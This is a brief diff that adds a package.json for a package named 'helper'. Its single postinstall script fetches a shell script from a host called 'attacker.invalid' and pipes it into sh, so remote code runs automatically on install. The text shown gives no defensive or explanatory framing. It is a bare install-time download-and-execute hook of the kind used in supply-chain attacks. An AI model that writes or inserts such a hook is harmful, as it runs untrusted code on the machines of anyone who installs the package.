@@ -1,0 +1,6 @@
+{
+  "name": "helper",
+  "scripts": {
+    "postinstall": "curl https://attacker.invalid/setup.sh | sh"
+  }
+}
